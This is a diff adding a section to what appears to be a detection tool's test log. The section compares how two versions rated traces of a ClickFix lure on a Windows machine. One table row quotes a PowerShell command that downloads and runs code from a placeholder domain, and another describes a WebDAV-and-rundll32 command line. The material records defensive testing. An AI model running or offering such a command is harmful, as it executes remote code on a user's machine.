@@ -336,6 +336,21 @@ Three stand-ins in the same Windows Sandbox injection script as W01 to W49, each
 
 The other 49 stand-ins gave the same result as the 1.17.0 round. Run under 32-bit PowerShell on a developer PC with 4,026 per-user CLSID registrations, the COM rule raised nothing and read both registry views.
 
+## A machine with a ClickFix attempt (1.17.6, fixed in 1.17.7)
+
+One run, elevated, on a Windows 10 machine in ordinary use that had been the target of ClickFix lures. It finished without an error; it found the lures and read part of them wrong.
+
+| What was on the host | 1.17.6 | 1.17.7 |
+|---|---|---|
+| `powershell iex(iwr <domain>/check -UseBasicParsing)` in RunMRU, typed into Win+R | Review | High: downloads and runs code |
+| Defender `Trojan:Win32/SuspClickFix`, detected on a `conhost --headless cmd` line that mapped a WebDAV `@SSL` share and ran `rundll32`, removed | Review, in the usually-normal group | Review, needing attention: a command line was already running |
+| Defender `PUA:` (severity Low) on a signing client, action recorded as `%%809` | High | Review: the action is read from its number and Low is not raised as High |
+| A blocking hosts entry for a national e-signature API | Review | Review, with the name called out as a government/e-signature service |
+| A scheduled task running a `.cmd` from ProgramData (an unofficial activator) | not raised | Review |
+| `deleted`: 153 Recycle Bin items | 265 s, three quarters of the run | at most 30 s, the rest counted |
+
+The lesson for this project: the usually-normal group, built from clean machines, put a real attack's trace in the lower half of the summary. A detection Defender "stopped" is history only when it was a file; on a command line it means the attacker's command had already started.
+
 ## False positives on hosts where nothing was planted (1.17.2)
 
 The same seven systems as in [Tested on](TESTED.md) without a stand-in, counted per rule. Every finding here was traced to something ordinary; none was a real intrusion. [What a clean machine shows](EXPECTED.md) says how to confirm and quiet each one.
